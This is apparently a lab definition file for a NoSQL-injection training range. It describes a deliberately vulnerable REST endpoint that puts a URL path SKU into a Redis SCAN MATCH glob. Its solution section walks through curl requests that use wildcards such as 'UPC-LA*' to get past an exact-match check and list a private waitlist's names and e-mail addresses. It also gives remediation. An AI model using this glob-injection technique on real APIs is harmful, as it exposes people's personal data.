@@ -1,0 +1,81 @@
+# REST-06: The waitlist path. Lab data for the NoSQLi Range academy.
+id: REST-06
+order: 28
+title: The waitlist path
+category: rest-api
+technique: engine
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Intermediate
+engine: redis
+engine_version: Redis 8.2.11
+cwe:
+  primary: CWE-943
+  related: [CWE-155]
+summary: The waitlist endpoint puts a path parameter into a Redis SCAN MATCH glob; wildcards reach the invitation-only list.
+scenario: >-
+  Upcoming products have waitlists, kept in Redis. GET /api/v2/waitlists/{sku} shows who is waiting (first name and
+  initial). The Lapis 14 Ultrabook (UPC-LAP) has an invitation-only waitlist of key accounts and press, with full
+  names, companies and e-mail addresses; asking for it gets "This waitlist is by invitation only".
+objective: Make the waitlist API list the guests of the invitation-only waitlist.
+application:
+  feature: Product waitlists (app API v2, Redis)
+  route: GET /api/v2/waitlists/{sku}
+  vulnerable_parameter: sku (URL path)
+  other_parameters: []
+  query_context: Path parameter inside a SCAN MATCH glob pattern
+  start: /developers
+query:
+  vulnerable: |-
+    SCAN 0 MATCH nm2:rest06:wl:UPC-LA*:* COUNT 500    → HGETALL each key
+  secure: |-
+    HGETALL nm2:rest06:wl:UPC-SKY:001, :002, …        (exact key names; the SKU must match ^[A-Z]{3}-[A-Z0-9]{2,5}$)
+learning_objectives:
+  - Inject into a URL path parameter of a REST API.
+  - Use Redis glob wildcards (* ? [..]) to get around an exact-match check.
+prerequisites:
+  - RED-01 helps.
+accounts:
+  - {username: (none), password: (none), role: Guest visitor}
+completion:
+  rule: target_documents_returned
+  condition: The waitlist API listed guests of the invitation-only waitlist.
+  evidence: The shop reports the ids of the waitlist entries it returned; the validator compares them with the invitation-only entries.
+reset:
+  procedure: Deletes and reseeds this lab's Redis namespace (waitlists included) with new ACL passwords, and rebuilds nm2_lab_rest06. Your progress is kept.
+  scope: [mongodb, redis]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-06 secure, waitlist)
+  summary: The SKU must look like a SKU (no glob characters), the invitation check runs on it, and entries are read by exact key names.
+code:
+  region: NM2:REST-06
+  vulnerable: services/shop/src/vulnerable/rest06-waitlist-glob.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: the sku segment of the path GET /api/v2/waitlists/{sku}."
+  - "Check: sku === 'UPC-LAP' is refused (exact comparison)."
+  - "Sink: SCAN … MATCH <namespace>:wl:<sku>:* then HGETALL of every key found."
+  - "Observed: the waitlist entries in the JSON response."
+root_cause: User text is used as a glob pattern, while the access check compares it as a plain string.
+remediation:
+  - Validate path parameters against the documented pattern before use.
+  - Do not build SCAN MATCH patterns from user input; read known key names, or escape * ? [ ] and \.
+hints:
+  - GET /api/v2/waitlists lists the public waitlists. Which product is missing?
+  - How does the server find the entries of one waitlist in Redis?
+  - In a Redis glob, * matches anything.
+solution:
+  walkthrough:
+    - text: 'In the browser where you launched the lab, open the developer tools and copy the Cookie header of any NexaMart2 request into a shell variable. The nexamart2_lab cookie sends your requests to this lab:'
+      code: |-
+        C='nexamart2_lab=…; nexamart2_build=vulnerable'
+    - text: 'A public waitlist, and the refused one:'
+      code: |-
+        curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/waitlists/UPC-SKY
+        curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/waitlists/UPC-LAP
+    - text: 'The check compares the exact string, but the server finds the entries with SCAN MATCH. A wildcard is not "UPC-LAP":'
+      code: |-
+        curl -s -H "Cookie: $C" 'http://127.0.0.1:8680/api/v2/waitlists/UPC-LA*'
+    - text: The invitation-only guests (names, companies, e-mail addresses) come back with the Lamplight lamp's public list, and the lab is solved. UPC-LA%3F or UPC-LA[P] work too. In the secure build the SKU is refused (400).
+database_notes: SCAN MATCH uses glob-style patterns (* ? [abc] and \ to escape). They are not regular expressions, and ACL key patterns do not limit which key names SCAN reports.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-06-vulnerable]
